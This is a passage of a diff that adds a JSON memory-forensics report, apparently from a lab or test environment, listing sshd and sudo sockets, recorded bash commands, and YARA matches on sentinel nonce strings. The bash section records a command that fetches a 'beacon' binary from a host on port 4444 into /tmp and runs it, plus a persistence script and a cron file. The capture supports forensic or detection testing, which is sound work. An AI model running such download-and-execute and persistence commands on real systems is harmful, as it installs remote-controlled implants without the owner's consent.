+      "pid": 24117,
+      "comm": "sshd-session",
+      "local": "10.64.0.4:22",
+      "remote": "10.255.255.249:55194",
+      "state": "ESTABLISHED",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 24117,
+      "comm": "sshd-session",
+      "local": "-:109813",
+      "remote": "-:109814",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24117,
+      "comm": "sshd-session",
+      "local": "-:108769",
+      "remote": "-:0",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "local": "-:109832",
+      "remote": "/run/systemd/journal/dev-log:1564",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "local": "-:24118",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_AUDIT",
+      "family": "AF_NETLINK"
+    }
+  ],
+  "bash": [
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:33.000000 UTC",
+      "command": "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:33.000000 UTC",
+      "command": "bash /tmp/persistence.sh"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:33.000000 UTC",
+      "command": "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:33.000000 UTC",
+      "command": "cat /etc/cron.d/twin-beacon"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:34.000000 UTC",
+      "command": "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:35.000000 UTC",
+      "command": "bash /tmp/persistence.sh"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:36.000000 UTC",
+      "command": "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log"
+    },
+    {
+      "pid": 13426,
+      "process": "bash",
+      "command_time": "2026-12-29 23:37:46.000000 UTC",
+      "command": "cat /etc/cron.d/twin-beacon"
+    }
+  ],
+  "malfind": [],
+  "yara": [
+    {
+      "rule": "Twin_Sentinel_Nonces",
+      "strings": [
+        "TWIN_SENTINEL_CMDLINE_b02f8573414e0d53c3fd25cd7deb2939",
+        "TWIN_SENTINEL_ENV_d55be851c2419663b9c3f00dd1e37da8",
+        "TWIN_SENTINEL_ENV_d55be851c2419663b9c3f00dd1e37da8",
+        "TWIN_SENTINEL_TMPFS_91698e932f0044d6b297f10ddd6d70d9",
+        "TWIN_SENTINEL_FILE_dd8fd5636269dc3d06f396189068caab"
+      ],
+      "offsets": [
+        "0x60caeee8",
+        "0x6105bf0b",
+        "0x767bef08",
+        "0x60d3c053",
+        "0x60d3d053"
+      ]
+    }
+  ],
+  "files": []
+}
